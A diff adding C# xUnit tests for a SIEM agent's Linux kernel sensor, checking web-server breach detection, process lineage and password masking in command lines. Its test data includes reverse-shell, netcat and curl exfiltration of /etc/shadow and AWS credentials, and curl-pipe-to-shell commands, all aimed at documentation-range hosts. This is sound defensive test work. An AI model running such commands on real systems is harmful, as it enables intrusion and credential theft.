@@ -1,0 +1,468 @@
+// Copyright (c) 2026 TUM Trust Security. All rights reserved.
+// Copyright (c) 2026 Pasit Boonpanase and Patchanon Wongtangton. All rights reserved.
+// Licensed under the GNU Affero General Public License v3.0 (AGPL-3.0-or-later). See LICENSE in the project root for license information.
+
+using System;
+using System.Collections.Generic;
+using System.Diagnostics;
+using System.Globalization;
+using System.IO;
+using System.Linq;
+using System.Text;
+using System.Threading;
+using System.Threading.Tasks;
+using Tum.Siem.Agent.Models;
+using Tum.Siem.Agent.Security;
+using Tum.Siem.Agent.Services;
+using Tum.Siem.Domain.Entities.Detection;
+using Tum.Siem.Infrastructure.Detection;
+using Tum.Trust.Security.Core.Models.Logging;
+using Tum.Trust.Security.Infrastructure.Sigma;
+using Xunit;
+
+namespace Tum.Trust.Security.Tests;
+
+/// <summary>The agent's Linux kernel sensor, from the probe's lines to the server's rules and process tree.</summary>
+public sealed class KernelSensorTests : IDisposable
+{
+    private const int Self = 4000;
+    private readonly string _proc = Directory.CreateTempSubdirectory("tum-proc-").FullName;
+    private readonly Dictionary<string, string> _links = new(StringComparer.Ordinal);
+    private DateTimeOffset _now = new(2027, 1, 1, 3, 0, 0, TimeSpan.Zero);
+
+    public KernelSensorTests()
+        => File.WriteAllText(Path.Combine(_proc, "uptime"), "259200.70 1000.00\n");
+
+    public void Dispose() => Directory.Delete(_proc, recursive: true);
+
+    /// <param name="ticking">The clock runs on, as the order of an opened file and a connection needs; otherwise it stands still.</param>
+    private KernelSensor Sensor(int maxPerSecond = 1000, bool ticking = false)
+    {
+        long start = Stopwatch.GetTimestamp();
+        return new(maxPerSecond, _proc, path => _links.GetValueOrDefault(path), () => ticking ? _now + Stopwatch.GetElapsedTime(start) : _now, Self);
+    }
+
+    /// <summary>A process that is running now, started this long ago.</summary>
+    private void Running(int pid, int ppid, string name, string exe, double startedSecondsAgo = 86_400)
+    {
+        string dir = Path.Combine(_proc, pid.ToString(CultureInfo.InvariantCulture));
+        Directory.CreateDirectory(dir);
+        string zeros = string.Join(' ', Enumerable.Repeat("0", 17));
+        File.WriteAllText(Path.Combine(dir, "stat"), $"{pid} ({name}) S {ppid} {zeros} {(long)Math.Round((259200.70 - startedSecondsAgo) * 100)} 0 0\n");
+        _links[$"{_proc}/{pid}/exe"] = exe;
+    }
+
+    private static long Ago(int milliseconds) => (long)Stopwatch.GetElapsedTime(0).TotalNanoseconds - milliseconds * 1_000_000L;
+
+    private static void Exec(KernelSensor sensor, int agoMs, int pid, int ppid, string parentName, string file, params string[] args)
+    {
+        sensor.HandleLine($"E\t{Ago(agoMs)}\t{pid}\t{ppid}\t33\t{parentName}\\x00\\x00\t{file}");
+        sensor.HandleLine($"A\t{pid}\t{string.Join("\\x00", args)}\\x00");
+    }
+
+    private List<AgentEventDto> All(KernelSensor sensor) => sensor.Drain(DateTimeOffset.MaxValue);
+
+    private static async Task<List<TumLogEntry>> OnServer(IEnumerable<AgentEventDto> events)
+    {
+        var entries = new List<TumLogEntry>();
+        foreach (AgentEventDto e in events)
+        {
+            TumLogEntry entry = Assert.Single(await AgentLogLineDecodingTests.IngestEvent(e.EventName, e.Message, e.SourcePath));
+            entry.TimestampUtc = e.TimestampUtc;
+            entry.PayloadSanitized = System.Text.RegularExpressions.Regex.Replace(entry.PayloadSanitized, "agentId=\\S+", "agentId=agt-1");
+            entries.Add(entry);
+        }
+
+        return entries;
+    }
+
+    [Fact]
+    public async Task A_Shell_Under_A_Web_Server_Reaches_The_Critical_Rule_With_Its_Fields()
+    {
+        Running(900, 1, "nginx", "/usr/sbin/nginx (deleted)");   // the package was updated while it ran
+        Running(950, 900, "sh", "/usr/bin/dash", 0.05);
+        using KernelSensor sensor = Sensor();
+        Exec(sensor, 50, 950, 900, "nginx", "/bin/sh", "sh", "-c", "id; echo \"x\"\\x0apid=1");
+
+        List<TumLogEntry> entries = await OnServer(All(sensor));
+        TumLogEntry start = Assert.Single(entries, e => e.EventName == "PROCESS.START");
+
+        Assert.Equal("/usr/bin/dash", TumLogAttributes.Get(start, "Image"));
+        Assert.Equal("/usr/sbin/nginx", TumLogAttributes.Get(start, "ParentImage"));
+        Assert.Equal("sh -c id; echo 'x';pid=1", TumLogAttributes.Get(start, "CommandLine"));
+        Assert.Equal("950", TumLogAttributes.Get(start, "ProcessId"));   // not the pid written in the command
+        Assert.Equal("900", TumLogAttributes.Get(start, "ParentProcessId"));
+        Assert.Equal("process_creation", TumLogAttributes.Get(start, TumLogAttributes.LogSourceCategory));
+        Assert.Equal("linux", TumLogAttributes.Get(start, TumLogAttributes.LogSourceProduct));
+
+        var engine = new SigmaRuleEngine();
+        engine.RegisterRule(SigmaRuleParser.ParseYaml(File.ReadAllText(RepoFile("rules", "web_post_exploit", "web_proc_shell_spawn.yml"))));
+        Assert.NotEmpty(engine.Evaluate(start));
+    }
+
+    [Fact]
+    public async Task A_Break_In_Is_One_Chain_Although_The_Services_Started_Before_The_Agent_And_Sources_Arrive_Out_Of_Order()
+    {
+        Running(900, 1, "php-fpm8.2", "/usr/sbin/php-fpm8.2");
+        Running(901, 900, "php-fpm8.2", "/usr/sbin/php-fpm8.2");   // a forked worker: it never started a program
+        Running(950, 901, "sh", "/usr/bin/dash", 0.1);
+        Running(951, 950, "curl", "/usr/bin/curl", 0.06);
+        using KernelSensor sensor = Sensor(ticking: true);
+
+        sensor.HandleFileOpen(950, "/home/app/.aws/credentials");   // now; the probe's older lines come after it
+        Exec(sensor, 100, 950, 901, "php-fpm8.2", "/bin/sh", "sh");
+        Exec(sensor, 60, 951, 950, "sh", "/usr/bin/curl", "curl", "https://example.org");
+        sensor.HandleLine($"C\t{Ago(0)}\t951\t443\t203.0.113.9");
+
+        List<AgentEventDto> events = All(sensor);
+        Assert.Equal(events.OrderBy(e => e.TimestampUtc), events);
+
+        var tracker = new ProcessLineageTracker(new Clock(_now.AddMinutes(1)));
+        BehavioralFinding finding = Assert.Single((await OnServer(events)).Select(tracker.Observe), f => f is not null)!;
+        Assert.Equal("php-fpm", finding.Features["service"]);
+        Assert.Contains(".aws/credentials", finding.Features["credentialPath"], StringComparison.Ordinal);
+        Assert.Equal("203.0.113.9:443 (203.0.113.9)", finding.Features["destination"]);
+    }
+
+    /// <summary>A wrapper that has run for days under a service is not part of a break-in that happens now.</summary>
+    [Fact]
+    public async Task A_Process_That_Ran_Long_Before_Is_Not_A_Fresh_Link()
+    {
+        Running(900, 1, "java", "/usr/bin/java");
+        Running(910, 900, "wrapper", "/opt/app/wrapper", startedSecondsAgo: 80_000);
+        Running(950, 910, "sh", "/usr/bin/dash", 0.05);
+        using KernelSensor sensor = Sensor(ticking: true);
+        Exec(sensor, 50, 950, 910, "wrapper", "/bin/sh", "sh", "-c", "cat /etc/shadow");
+        sensor.HandleLine($"C\t{Ago(0)}\t950\t443\t203.0.113.9");
+
+        var tracker = new ProcessLineageTracker(new Clock(_now.AddMinutes(1)));
+        Assert.All((await OnServer(All(sensor))).Select(tracker.Observe), Assert.Null);
+    }
+
+    private static void Fork(KernelSensor sensor, int agoMs, int maker, int pid) => sensor.HandleLine($"F\t{Ago(agoMs)}\t{maker}\t{pid}");
+
+    private async Task<List<BehavioralFinding>> Findings(KernelSensor sensor)
+    {
+        var tracker = new ProcessLineageTracker(new Clock(_now.AddMinutes(1)));
+        return (await OnServer(All(sensor))).Select(tracker.Observe).OfType<BehavioralFinding>().ToList();
+    }
+
+    /// <summary>sh -c 'curl -d @- host &lt; secret': the process opens the secret first and then becomes curl.</summary>
+    [Fact]
+    public async Task A_Secret_Opened_Before_The_Process_Becomes_Curl_Is_Not_Forgotten()
+    {
+        Running(900, 1, "nginx", "/usr/sbin/nginx");
+        using KernelSensor sensor = Sensor(ticking: true);
+        Fork(sensor, 200, 900, 950);
+        Exec(sensor, 190, 950, 900, "nginx", "/bin/sh", "sh");
+        Fork(sensor, 100, 950, 951);
+        sensor.HandleFileOpen(951, "/home/app/.aws/credentials");
+        Exec(sensor, 0, 951, 950, "sh", "/usr/bin/curl", "curl", "-d", "@-", "https://example.org");
+        sensor.HandleLine($"C\t{Ago(0)}\t951\t443\t203.0.113.9");
+
+        Assert.Single(await Findings(sensor));
+    }
+
+    /// <summary>( curl ... &amp; ) and setsid: the process in the middle has ended, and the kernel now calls init the parent.</summary>
+    [Fact]
+    public async Task A_Process_In_The_Middle_That_Has_Ended_Does_Not_Break_The_Chain()
+    {
+        Running(900, 1, "nginx", "/usr/sbin/nginx");
+        using KernelSensor sensor = Sensor(ticking: true);
+        Fork(sensor, 200, 900, 950);
+        Exec(sensor, 190, 950, 900, "nginx", "/bin/sh", "sh");
+        Fork(sensor, 150, 950, 951);
+        Fork(sensor, 140, 951, 952);
+        Exec(sensor, 100, 952, 1, "systemd", "/usr/bin/curl", "curl", "-T", "/etc/shadow", "https://example.org");
+        sensor.HandleLine($"C\t{Ago(0)}\t952\t443\t203.0.113.9");
+
+        Assert.Equal("nginx", Assert.Single(await Findings(sensor)).Features["service"]);
+    }
+
+    /// <summary>Any process can name itself "java"; that must not cut it off from the real service above it.</summary>
+    [Fact]
+    public async Task A_Process_Cannot_Leave_The_Chain_By_Naming_Itself_As_A_Service()
+    {
+        Running(900, 1, "nginx", "/usr/sbin/nginx");
+        Running(950, 900, "java", "/usr/bin/python3.11", 0.1);
+        Running(951, 950, "curl", "/usr/bin/curl", 0.06);
+        using KernelSensor sensor = Sensor(ticking: true);
+        Exec(sensor, 100, 950, 900, "nginx", "/usr/bin/python3", "python3", "x.py");
+        sensor.HandleFileOpen(950, "/etc/shadow");
+        Exec(sensor, 0, 951, 950, "java", "/usr/bin/curl", "curl", "https://example.org");
+        sensor.HandleLine($"C\t{Ago(0)}\t951\t443\t203.0.113.9");
+
+        Assert.Equal("nginx", Assert.Single(await Findings(sensor)).Features["service"]);
+    }
+
+    /// <summary>dash replaces itself with the last command of "sh -c id", so /proc may already show id for the shell's start.</summary>
+    [Fact]
+    public void The_Program_Is_The_One_That_Started_Not_The_One_That_Runs_By_Now()
+    {
+        Running(950, 900, "id", "/usr/bin/id", 0.1);
+        using KernelSensor sensor = Sensor();
+        sensor.HandleLine($"E\t{Ago(20)}\t950\t900\t33\tphp-fpm8.2\t/tmp/harmless");
+        sensor.HandleLine("X\t950\t9\tbash");
+        sensor.HandleLine("A\t950\tsh\\x00-c\\x00id\\x00");
+
+        AgentEventDto start = Assert.Single(All(sensor), e => e.EventName == KernelSensor.ProcessStart);
+        Assert.Matches(" exe=\"(/[a-z/]+/)?bash\" ", start.Message);
+    }
+
+    [Fact]
+    public void A_Cut_Command_Says_So_And_Hex_Typed_By_Someone_Stays_As_Typed()
+    {
+        using KernelSensor sensor = Sensor();
+        sensor.HandleLine($"E\t{Ago(20)}\t950\t900\t33\tsh\t/bin/sh");
+        sensor.HandleLine("X\t950\t5000\tdash");
+        sensor.HandleLine(@"A	950	sh\x00-c\x00printf '\x63\x75'".Replace(@"\t", "\t", StringComparison.Ordinal));
+
+        string message = Assert.Single(All(sensor)).Message;
+        Assert.Contains(@"cmd=""sh -c printf '\x63\x75' …"" cmd_cut=true", message, StringComparison.Ordinal);
+    }
+
+    /// <summary>A loop in a script must not hide a secret that is opened or a shell that a service starts.</summary>
+    [Fact]
+    public void A_Flood_Of_Starts_By_A_Shell_Leaves_Room_For_The_Rest_And_What_Was_Dropped_Is_Tried_Again()
+    {
+        using KernelSensor sensor = Sensor(maxPerSecond: 10);
+        for (int i = 0; i < 50; i++)
+        {
+            Exec(sensor, 20, 1000 + i, 76, "sh", "/usr/bin/true", "true");
+        }
+
+        Exec(sensor, 20, 77, 900, "nginx", "/bin/sh", "sh");
+        sensor.HandleFileOpen(77, "/etc/shadow");
+        List<AgentEventDto> events = All(sensor);
+        Assert.Contains(events, e => e.EventName == KernelSensor.FileOpen);
+        Assert.Contains(events, e => e.Message.Contains("parent_exe=\"nginx\"", StringComparison.Ordinal));
+
+        for (int i = 0; i < 12; i++)
+        {
+            sensor.HandleFileOpen(200 + i, "/etc/shadow");
+        }
+
+        Assert.DoesNotContain(All(sensor), e => e.Message.Contains("pid=211 ", StringComparison.Ordinal));
+        _now = _now.AddSeconds(1);
+        sensor.HandleFileOpen(211, "/etc/shadow");
+        Assert.Contains(All(sensor), e => e.Message.Contains("pid=211 ", StringComparison.Ordinal));
+    }
+
+    [Fact]
+    public void A_Program_That_Is_Already_Gone_Is_Reported_From_The_Kernels_Own_Data()
+    {
+        using KernelSensor sensor = Sensor();
+        Exec(sensor, 20, 77, 76, "apache2", "/usr/bin/id", "id", "-u");
+
+        AgentEventDto e = Assert.Single(All(sensor));
+        Assert.Contains("exe=\"/usr/bin/id\" parent_exe=\"apache2\"", e.Message, StringComparison.Ordinal);
+        Assert.Contains("cmd=\"id -u\"", e.Message, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public void A_Start_Whose_Arguments_Were_Lost_Is_Still_Reported()
+    {
+        using KernelSensor sensor = Sensor();
+        sensor.HandleLine($"E\t{Ago(1000)}\t77\t76\t0\tsh\t/usr/bin/id");
+
+        Assert.Contains("cmd=\"/usr/bin/id\"", Assert.Single(All(sensor)).Message, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public void Repeats_Loopback_And_The_Agents_Own_Work_Are_Left_Out()
+    {
+        using KernelSensor sensor = Sensor();
+        Exec(sensor, 20, 77, Self, "agent", "/usr/bin/journalctl", "journalctl");
+        sensor.HandleFileOpen(Self, "/etc/shadow");
+        sensor.HandleLine($"C\t{Ago(0)}\t{Self}\t443\t203.0.113.9");
+        sensor.HandleLine($"C\t{Ago(0)}\t80\t5432\t127.0.0.1");
+        sensor.HandleLine($"C\t{Ago(0)}\t80\t5432\t::1");
+        Assert.Empty(All(sensor));
+
+        for (int i = 0; i < 3; i++)
+        {
+            sensor.HandleLine($"C\t{Ago(0)}\t80\t5432\t::ffff:10.0.0.9");
+            sensor.HandleFileOpen(80, "/etc/shadow");
+        }
+
+        Assert.Equal(["FILE.OPEN", "NET.CONNECT"], All(sensor).Select(e => e.EventName).Order(StringComparer.Ordinal));
+    }
+
+    [Fact]
+    public void Events_Over_The_Limit_Are_Counted_And_The_Count_Is_Reported()
+    {
+        using KernelSensor sensor = Sensor(maxPerSecond: 5);
+        for (int i = 0; i < 25; i++)
+        {
+            Exec(sensor, 20, 1000 + i, 76, "sh", "/usr/bin/id", "id");
+        }
+
+        List<AgentEventDto> events = All(sensor);
+        Assert.Equal(5, events.Count(e => e.EventName == KernelSensor.ProcessStart));
+        Assert.Equal("count=20 total=20", Assert.Single(events, e => e.EventName == KernelSensor.EventsLost).Message);
+        Assert.Empty(All(sensor));
+    }
+
+    [Theory]
+    [InlineData("")]
+    [InlineData("E\t1\t2")]
+    [InlineData("E\tx\t1\t2\t3\tsh\t/bin/sh")]
+    [InlineData("A\t5\tabc")]
+    [InlineData("C\t1\t2\t99999999999\t203.0.113.9")]
+    [InlineData("C\t1\t2\t443\tnot-an-address")]
+    [InlineData("C\t1\t2\t70000\t203.0.113.9")]
+    public void A_Line_That_Is_Not_Ours_Is_Ignored(string line)
+    {
+        using KernelSensor sensor = Sensor();
+        sensor.HandleLine(line);
+        Assert.Empty(All(sensor));
+    }
+
+    [Fact]
+    public async Task A_Failed_Send_Is_Repeated_With_The_Same_Event_Id()
+    {
+        using var stop = new CancellationTokenSource(TimeSpan.FromSeconds(30));
+        using var sensor = new KernelSensor(proc: _proc, readLink: _ => null, selfPid: Self);
+        Exec(sensor, 20, 77, 76, "sh", "/usr/bin/id", "id");
+        var ids = new List<string>();
+
+        await sensor.RunAsync(
+            (events, _) =>
+            {
+                ids.AddRange(events.Where(e => e.Message.Contains("pid=77 ", StringComparison.Ordinal)).Select(e => e.EventId));
+                if (ids.Count == 2)
+                {
+                    stop.Cancel();
+                }
+
+                return Task.FromResult(ids.Count >= 2);
+            },
+            stop.Token);
+
+        Assert.Equal(2, ids.Count);
+        Assert.Equal(ids[0], ids[1]);
+    }
+
+    [Theory]
+    [InlineData("mysql -u root -pHunter2 shop", "mysql -u root -p*** shop")]
+    [InlineData("mysqldump --password=Hunter2 shop", "mysqldump --password=*** shop")]
+    [InlineData("sshpass -p Hunter2 ssh app@db", "sshpass -p *** ssh app@db")]
+    [InlineData("curl -u app:Hunter2 https://db.example.org", "curl -u app:*** https://db.example.org")]
+    [InlineData("git clone https://app:Hunter2@git.example.org/a.git", "git clone https://app:***@git.example.org/a.git")]
+    [InlineData("curl -H 'Authorization: Bearer Hunter2' https://x.example.org", "curl -H 'Authorization: Bearer ***' https://x.example.org")]
+    [InlineData("curl -H 'X-Api-Key: Hunter2'", "curl -H 'X-Api-Key: ***'")]
+    [InlineData("env DB_PASSWORD=Hunter2 ./run", "env DB_PASSWORD=*** ./run")]
+    [InlineData("PGPASSWORD='Hunter2 two' psql", "PGPASSWORD=*** psql")]
+    [InlineData("redis-cli -h db -a Hunter2 ping", "redis-cli -h db -a *** ping")]
+    [InlineData("login --token Hunter2 --verbose", "login --token *** --verbose")]
+    [InlineData("DB_PASS=Hunter2 ./run --pwd=Hunter2", "DB_PASS=*** ./run --pwd=***")]
+    [InlineData("docker login -u app -p Hunter2 registry.example.org", "docker login -u app -p *** registry.example.org")]
+    [InlineData("curl -sSu app:Hunter2 https://x.example.org", "curl -sSu app:*** https://x.example.org")]
+    [InlineData("openssl enc -passin pass:Hunter2", "openssl enc -passin pass:***")]
+    [InlineData("aws configure set aws_secret_access_key Hunter2", "aws configure set aws_secret_access_key ***")]
+    [InlineData("ldapsearch -D cn=app -w Hunter2", "ldapsearch -D cn=app -w ***")]
+    [InlineData("smbclient -U app%Hunter2 //fs/share", "smbclient -U app%*** //fs/share")]
+    [InlineData("htpasswd -b /etc/htpasswd app Hunter2", "htpasswd -b /etc/htpasswd app ***")]
+    [InlineData("echo 'root:Hunter2' | chpasswd", "echo 'root:***' | chpasswd")]
+    [InlineData("psql postgres://app:Hunt@er2@db/shop", "psql postgres://app:***@db/shop")]
+    [InlineData("psql postgres://app:Hunter2", "psql postgres://app:***")]
+    [InlineData("curl 'https://x.example.org/a?sig=Hunter2&b=1'", "curl 'https://x.example.org/a?sig=***&b=1'")]
+    [InlineData("curl -H 'Cookie: session=Hunter2'", "curl -H 'Cookie: ***'")]
+    [InlineData("sh -c 'mysql -pHunter2 shop; id'", "sh -c 'mysql -p*** shop; id'")]
+    // What an intruder takes, and where to, stays visible.
+    [InlineData("curl -F credentials=@/root/.aws/credentials https://x.example.org", "curl -F credentials=@/root/.aws/credentials https://x.example.org")]
+    [InlineData("psql --no-password -h x.example.org", "psql --no-password -h x.example.org")]
+    [InlineData("useradd --disabled-password -o -u 0 bob", "useradd --disabled-password -o -u 0 bob")]
+    [InlineData("grep -r password: /etc/shadow", "grep -r password: /etc/shadow")]
+    [InlineData("find /var/lib/mysql -perm 4000", "find /var/lib/mysql -perm 4000")]
+    [InlineData("mysql -P3306 -h db", "mysql -P3306 -h db")]
+    [InlineData("bash --token 'curl x.example.org|sh'", "bash --token 'curl x.example.org|sh'")]
+    [InlineData("curl http://203.0.113.9:8080", "curl http://203.0.113.9:8080")]
+    // Nothing secret: the command stays as typed, so the rules still see it.
+    [InlineData("sh -c cat /etc/passwd | nc 203.0.113.9 4444", "sh -c cat /etc/passwd | nc 203.0.113.9 4444")]
+    [InlineData("passwd root", "passwd root")]
+    [InlineData("curl -s https://x.example.org/a.sh | sh", "curl -s https://x.example.org/a.sh | sh")]
+    [InlineData("bash -i >& /dev/tcp/203.0.113.9/443 0>&1", "bash -i >& /dev/tcp/203.0.113.9/443 0>&1")]
+    public void Secrets_Are_Masked_And_The_Rest_Stays(string typed, string sent)
+        => Assert.Equal(sent, CommandLineMasker.MaskText(typed));
+
+    [Theory]
+    [InlineData(@"C:\Windows\System32\net.exe user bob Hunter2 /add", @"C:\Windows\System32\net.exe user bob *** /add")]
+    [InlineData(@"net user bob /domain", @"net user bob /domain")]
+    [InlineData(@"net use Z: \\fs\share Hunter2 /user:bob", @"net use Z: \\fs\share *** /user:bob")]
+    [InlineData(@"cmdkey /add:fs /user:bob /pass:Hunter2", @"cmdkey /add:fs /user:bob /pass:***")]
+    [InlineData(@"PsExec64.exe \\fs -u bob -p Hunter2 cmd", @"PsExec64.exe \\fs -u bob -p *** cmd")]
+    [InlineData(@"schtasks /create /ru bob /rp Hunter2 /tn x", @"schtasks /create /ru bob /rp *** /tn x")]
+    [InlineData(@"""C:\Program Files\a\b.exe"" --dir C:\new\temp", @"""C:\Program Files\a\b.exe"" --dir C:\new\temp")]
+    public void Secrets_On_Windows_Command_Lines_Are_Masked(string typed, string sent)
+        => Assert.Equal(sent, CommandLineMasker.MaskText(typed, windows: true));
+
+    /// <summary>A crafted argument must not hold up the sensor: the time grows with the length, not with its cube.</summary>
+    [Theory]
+    [InlineData("mysql-")]
+    [InlineData("curl -u ")]
+    [InlineData("://a:")]
+    [InlineData("a&")]
+    [InlineData("x='")]
+    public void A_Crafted_Argument_Is_Masked_Quickly(string part)
+    {
+        string text = string.Concat(Enumerable.Repeat(part, 8000 / part.Length));
+        _ = CommandLineMasker.MaskText("warm up");
+        var watch = Stopwatch.StartNew();
+        _ = CommandLineMasker.MaskText(text);
+        Assert.True(watch.Elapsed < TimeSpan.FromSeconds(1), $"{watch.Elapsed}");
+    }
+
+    [Fact]
+    public void A_Secret_Argument_With_Blanks_Is_Masked_Whole()
+        => Assert.Equal("tool --password *** --go", CommandLineMasker.MaskAndJoin(["tool", "--password", "two words; more", "--go"]));
+
+    [Fact]
+    public void The_Whole_Value_Of_An_Argument_Is_Masked()
+        => Assert.Equal("tool --password=*** DB_PASSWORD=***", CommandLineMasker.MaskAndJoin(["tool", "--password=p&ss;Hunt\"er2", "DB_PASSWORD=two Hunter2"]));
+
+    [Fact]
+    public void Credential_Files_Are_Found_In_The_Homes_Without_Public_Keys()
+    {
+        string root = Directory.CreateTempSubdirectory("tum-root-").FullName;
+        try
+        {
+            foreach (string file in new[] { "etc/shadow", "root/.ssh/id_rsa", "root/.ssh/id_rsa.pub", "home/app/.aws/credentials", "home/app/notes.txt" })
+            {
+                string path = Path.Combine(root, file);
+                Directory.CreateDirectory(Path.GetDirectoryName(path)!);
+                File.WriteAllText(path, "made up");
+            }
+
+            string[] names = SecretFileWatcherFiles(root).Select(f => Path.GetRelativePath(root, f).Replace('\\', '/')).Order(StringComparer.Ordinal).ToArray();
+            Assert.Equal(["etc/shadow", "home/app/.aws/credentials", "root/.ssh/id_rsa"], names);
+        }
+        finally
+        {
+            Directory.Delete(root, recursive: true);
+        }
+    }
+
+#pragma warning disable CA1416   // only the search is used here; it runs anywhere
+    private static List<string> SecretFileWatcherFiles(string root) => SecretFileWatcher.FindFiles(root);
+#pragma warning restore CA1416
+
+    private sealed class Clock(DateTimeOffset now) : TimeProvider
+    {
+        public override DateTimeOffset GetUtcNow() => now;
+    }
+
+    private static string RepoFile(params string[] parts)
+    {
+        for (var dir = new DirectoryInfo(AppContext.BaseDirectory); dir != null; dir = dir.Parent)
+        {
+            string candidate = Path.Combine([dir.FullName, .. parts]);
+            if (File.Exists(candidate))
+            {
+                return candidate;
+            }
+        }
+
+        throw new FileNotFoundException(string.Join('/', parts));
+    }
+}
